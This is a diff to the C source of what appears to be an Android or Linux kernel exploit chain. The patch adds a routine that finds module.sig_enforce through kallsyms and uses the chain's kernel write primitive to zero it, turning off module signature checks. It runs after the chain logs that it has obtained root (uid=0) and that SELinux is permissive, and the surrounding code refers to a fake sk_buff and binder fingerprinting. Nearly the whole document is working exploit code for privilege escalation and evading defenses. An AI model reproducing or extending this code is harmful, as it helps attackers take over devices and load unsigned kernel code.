@@ -53,6 +53,7 @@
 #include <unistd.h>
 
 #include "profile.h"
+#include "../common/ksyms_lookup.h"
 
 #ifndef IPV6_2292PKTOPTIONS
 #define IPV6_2292PKTOPTIONS 6
@@ -1573,6 +1574,54 @@ static int do_stage_b_write(uint64_t slide, uint64_t target, uint32_t delta,
     return 0;
 }
 
+/* Clear module.sig_enforce in this engine's own root/permissive window.
+ * The address comes only from the full symbol table or /proc/kallsyms.
+ * Stage B subtracts one from the 32-bit word holding the bool: 1 -> 0 while
+ * the upper 24 bits of the word are preserved.  Readback is mandatory. */
+static int self_clear_sig_enforce(uint64_t slide,
+                                  const struct sock_filter *filter,
+                                  const int cpus[RECLAIM_CPU_COUNT])
+{
+    unsigned long long target = 0;
+    int state = -1;
+    int r = ek_runtime_target("sig_enforce", slide, &target);
+
+    if (r != 1) {
+        sb_log("[*] sigclear: no sig_enforce symbol (lookup=%d)\n", r);
+        sb_log("SIGCLEAR=skipped_no_symbol\n");
+        return 0;
+    }
+    if (ek_sig_enforce_state(&state) != 0) {
+        sb_log("[*] sigclear: sig_enforce target=%#llx but parameter absent\n", target);
+        sb_log("SIGCLEAR=skipped_absent target=%#llx\n", target);
+        return 0;
+    }
+    if (state == 0) {
+        sb_log("[*] sigclear: already_zero target=%#llx\n", target);
+        sb_log("SIGCLEAR=already_zero target=%#llx\n", target);
+        return 0;
+    }
+    if (ek_sig_enforce_sysfs_try() == 0) {
+        sb_log("[*] sigclear: off_sysfs target=%#llx readback=0\n", target);
+        sb_log("SIGCLEAR=off_sysfs target=%#llx readback=0\n", target);
+        return 0;
+    }
+    sb_log("[*] sigclear: self primitive target=%#llx slide=%#llx\n",
+           (unsigned long long)target, (unsigned long long)slide);
+    if (!do_stage_b_write(slide, target, 1U, "sig_enforce", filter, cpus)) {
+        sb_log("SIGCLEAR=failed target=%#llx primitive=stage_b\n", target);
+        return -1;
+    }
+    state = -1;
+    if (ek_sig_enforce_state(&state) == 0 && state == 0) {
+        sb_log("[*] sigclear: off_primitive target=%#llx readback=0\n", target);
+        sb_log("SIGCLEAR=off_primitive target=%#llx readback=0\n", target);
+        return 0;
+    }
+    sb_log("SIGCLEAR=failed target=%#llx readback=%d\n", target, state);
+    return -1;
+}
+
 /* Chain-buffer geometry check for the loaded profile: the fake sk_buff
  * and fclone_ref must fit inside the 448-byte option buffer, the binder
  * fingerprint fields inside the 96-byte peek, and the option allocation
@@ -1970,7 +2019,7 @@ int main(int argc, char **argv)
     dump_cmd("  ex0| ", "id; grep -E '^(Uid|Gid|Cap)' /proc/self/status");
 
     /* --- 统一收尾边界（9.720）：打穿到 uid=0 且 SELinux permissive 实测成立即停，
-     * 不再在本进程内做任何 99490 late-load / 内联装载；注册与恢复 enforcing 交统一
+     * 不再在本进程内做任何内联装载；注册与恢复 enforcing 交统一
      * finalizer（EK_FINALIZE_SH，由 App 部署并导出同一份 EXTRACTKIT_* 环境）。 */
     {
         char eb = '?';
@@ -1991,6 +2040,12 @@ int main(int argc, char **argv)
         sb_log("[+] window verified: uid=0 euid=0 enforce=0 capeff=%#" PRIx64 "\n",
                capeff);
         fflush(stdout);
+        if (self_clear_sig_enforce(slide, filter, cpus) != 0) {
+            sb_log("CHAIN_FAIL sigclear_failed\n");
+            fflush(stdout);
+            for (;;)
+                pause();
+        }
         const char *fin = getenv("EK_FINALIZE_SH");
         if (!fin || fin[0] != '/' || strlen(fin) >= 512) {
             sb_log("FINALIZER_FAIL missing EK_FINALIZE_SH\n");
